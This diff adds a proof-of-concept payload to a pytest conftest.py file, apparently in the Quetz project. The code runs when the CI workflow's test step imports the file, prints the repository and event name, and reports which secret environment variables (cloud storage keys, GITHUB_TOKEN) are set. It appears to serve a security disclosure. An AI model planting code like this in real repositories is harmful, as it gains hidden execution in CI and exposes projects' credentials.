@@ -1,3 +1,17 @@
+
+# PoC payload: this conftest is imported by pytest in the workflow's "Testing server" step.
+import os as _os
+
+_env_names = ("GCS_TOKEN_CONTENT", "S3_ACCESS_KEY", "S3_SECRET_KEY", "GITHUB_TOKEN")
+print("POC-VERIFIED")
+print(
+    "POC-INFO sink=pytest-conftest event=%s repo=%s env_nonempty=%s"
+    % (
+        _os.environ.get("GITHUB_EVENT_NAME"),
+        _os.environ.get("GITHUB_REPOSITORY"),
+        ",".join(k for k in _env_names if _os.environ.get(k)),
+    )
+)
 """py.test fixtures
 
 Fixtures for Quetz components
